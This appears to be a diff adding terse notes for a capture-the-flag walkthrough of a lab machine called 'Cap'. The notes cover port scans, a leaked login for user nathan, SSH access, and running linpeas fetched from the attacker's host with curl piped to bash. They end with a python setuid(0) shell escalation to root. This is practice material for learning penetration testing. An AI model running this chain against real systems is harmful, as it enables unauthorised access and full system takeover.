@@ -1,0 +1,67 @@
+Cap machine
+
+Nmap scans
+#find open ports
+nmap -p- --min-rate=1000 -Pn -T4 [Target IP]
+
+#find and save opens port list
+ports=$(nmap -p- --min-rate=1000 -Pn -T4 [Target IP] | grep '^[0-9]' | cut -d '/' -f 1 | tr '\n' ',' | sed s/,$//)
+
+#full scan of the ports - it gets stuck for a couple minutes but eventually finishes
+nmap -p$ports -Pn -sC -sV [Target IP]
+
+
+Enumeration
+ftp [Target IP]
+
+Visit the IP in browser
+
+#in browser go to
+http://[target IP]/data/0
+
+Gaining User Access
+Username: nathan
+Password: Buck3tH4TF0RM3!
+
+#Optional test FTP access
+ftp [Target IP]
+
+#Better ssh
+ssh nathan@[Target IP]
+
+cat user.txt
+
+#Note that the user flag changes so the flag itself can't be included here
+
+
+Priv Esc
+
+wget https://github.com/peass-ng/PEASS-ng/releases/download/20260212-43b28429/linpeas.sh
+
+#In directory with linpeas.sh
+python3 -m http.server
+
+#Get IP if needed
+ip a show tun0
+
+#Remaining commands should be run in the SSH Session
+curl http://[Attacker IP]:8000/linpeas.sh | bash
+
+(It will prompt for password)
+Buck3tH4TF0RM3!
+
+
+#priv esc python script do one line at a time
+python3
+import os
+os.setuid(0)
+os.system("/bin/bash")
+
+whoami
+
+cd /root
+
+#Obtain root flag!
+cat root.txt
+
+
